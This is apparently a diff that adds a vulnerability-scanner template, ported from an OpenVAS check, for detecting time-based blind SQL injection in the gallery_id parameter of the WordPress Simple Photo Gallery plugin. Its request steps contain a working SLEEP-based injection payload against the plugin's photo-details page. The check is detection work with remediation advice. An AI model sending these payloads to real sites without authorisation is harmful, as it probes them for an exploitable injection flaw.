@@ -1,0 +1,168 @@
+# WordPress Simple Photo Gallery wppg_photo_details gallery_id blind SQL injection
+#
+# The simple-photo-gallery plugin (1.7.8 and earlier) puts the gallery_id
+# parameter of index.php/wppg_photogallery/wppg_photo_details/ into an SQL
+# query as a number without validation. The page shows no query result, so
+# the injection is proven by timing: a benign baseline sent twice, then a long
+# and a short random SLEEP(); each reply must be slowed by its own delay and
+# the longer must cost >= 2 s more, so a tarpit stays clean. Read-only.
+#
+# Source: OpenVAS/Greenbone NASL 2015/gb_wp_simple_photo_gall_blind_sql_inj_vuln.nasl (GPL-2.0-only)
+uid: 438fed07-435b-4c1d-b6d1-71aaabb0d571
+name: "WordPress Simple Photo Gallery gallery_id Parameter Blind SQL Injection"
+description: |
+  The WordPress Simple Photo Gallery plugin (1.7.8 and earlier) does not
+  sanitise the gallery_id parameter of its wppg_photo_details page before using
+  it in an SQL query, allowing unauthenticated blind SQL injection.
+
+  This check requests the photo details page at the site root, /wordpress and
+  /blog and requires the plugin path in the reply. It takes a benign baseline
+  twice, then sends two requests whose gallery_id makes the database sleep for
+  two different random delays. The finding is reported only when each reply is
+  slowed by its own delay and the longer delay costs measurably more than the
+  shorter one. Nothing is read from or written to the database.
+cves: []
+cvss: 7.5
+severity: high
+confidence_base: 0.30
+category: sqli
+tags: [wordpress, simple-photo-gallery, sqli, blind, time-based, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://wordpress.org/plugins/simple-photo-gallery/"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      let s1 = rand_int(4, 5);
+      #{ s1: s1, s2: s1 + 3 }
+    store_as: sc
+
+  # Pre-initialise every stored result a script or condition reads: a failed
+  # request leaves store_as unset and an undefined var would abort the test.
+  - id: init-gate
+    action: set_var
+    var_name: gate
+    var_value: {status: 0, body: null, duration_ms: 0}
+    loop:
+      over: ["", "/wordpress", "/blog"]
+      var: wp_dir
+
+  - id: init-base1
+    action: set_var
+    var_name: base1
+    var_value: {status: 0, body: null, duration_ms: 0}
+
+  - id: init-base2
+    action: set_var
+    var_name: base2
+    var_value: {status: 0, body: null, duration_ms: 0}
+
+  - id: init-sl1
+    action: set_var
+    var_name: sl1
+    var_value: {status: 0, body: null, duration_ms: 0}
+
+  - id: init-sl2
+    action: set_var
+    var_name: sl2
+    var_value: {status: 0, body: null, duration_ms: 0}
+
+  # ── 1. Simple Photo Gallery page present? ──────────────────────────────────
+  - id: gate-probe
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{wp_dir}}/index.php/wppg_photogallery/wppg_photo_details/?gallery_id=1"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 20
+    store_as: gate
+
+  - id: check-gate
+    action: script
+    code: |
+      let body = if type_of(gate.body) == "string" { gate.body } else { "" };
+      #{ ok: gate.status == 200 && body.contains("wp-content/plugins/simple-photo-gallery") }
+    store_as: gt
+
+  # ── 2. Benign baseline, twice ──────────────────────────────────────────────
+  - id: baseline-1
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{wp_dir}}/index.php/wppg_photogallery/wppg_photo_details/?gallery_id=1"
+    condition: "gt.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 30
+    store_as: base1
+
+  - id: baseline-2
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{wp_dir}}/index.php/wppg_photogallery/wppg_photo_details/?gallery_id=1"
+    condition: "gt.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 30
+    store_as: base2
+
+  - id: check-baseline
+    action: script
+    code: |
+      let ok = gt.ok && base1.status > 0 && base2.status > 0;
+      let d = if base1.duration_ms < base2.duration_ms { base1.duration_ms } else { base2.duration_ms };
+      #{ ok: ok && d < 10000, d: d }
+    store_as: bl
+
+  # ── 3. Long delay first, then the short one ────────────────────────────────
+  - id: sleep-long
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{wp_dir}}/index.php/wppg_photogallery/wppg_photo_details/?gallery_id=1%20AND%20(SELECT%20*%20FROM%20(SELECT(SLEEP({{sc.s2}})))nctq)"
+    condition: "bl.ok"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 40
+    store_as: sl2
+
+  - id: sleep-short
+    action: http_request
+    method: GET
+    port: "{{port}}"
+    path: "{{wp_dir}}/index.php/wppg_photogallery/wppg_photo_details/?gallery_id=1%20AND%20(SELECT%20*%20FROM%20(SELECT(SLEEP({{sc.s1}})))nctq)"
+    condition: "bl.ok && sl2.duration_ms >= bl.d + sc.s2 * 1000 - 1000 && sl2.duration_ms <= bl.d + sc.s2 * 1000 + 4000"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 40
+    store_as: sl1
+
+  - id: check-timing
+    action: script
+    code: |
+      let d1 = sl1.duration_ms - bl.d;
+      let d2 = sl2.duration_ms - bl.d;
+      let w1 = d1 >= sc.s1 * 1000 - 1000 && d1 <= sc.s1 * 1000 + 4000;
+      let w2 = d2 >= sc.s2 * 1000 - 1000 && d2 <= sc.s2 * 1000 + 4000;
+      let hit = bl.ok && sl1.status > 0 && sl2.status > 0 && w1 && w2 && (d2 - d1) >= 2000;
+      #{ hit: hit, found: if hit { "SLEEP" } else { "" } }
+    store_as: tm
+
+  - id: report-timing
+    action: match
+    source: tm.found
+    pattern: "^SLEEP$"
+    condition: "tm.hit"
+    on_match:
+      finding:
+        confidence_delta: 0.50
+        qod: 75
+        evidence: "Time-based SQLi in the gallery_id parameter of GET {{wp_dir}}/index.php/wppg_photogallery/wppg_photo_details/: gallery_id=1 AND (SELECT * FROM (SELECT(SLEEP(d)))x) delayed the reply by the injected d — baseline {{bl.d}} ms, SLEEP({{sc.s1}}) {{sl1.duration_ms}} ms, SLEEP({{sc.s2}}) {{sl2.duration_ms}} ms"
+        remediation: "Update the WordPress Simple Photo Gallery plugin to a release later than 1.7.8, or remove it; the gallery_id parameter must be cast to an integer or bound as a prepared-statement parameter."
+      stop: true
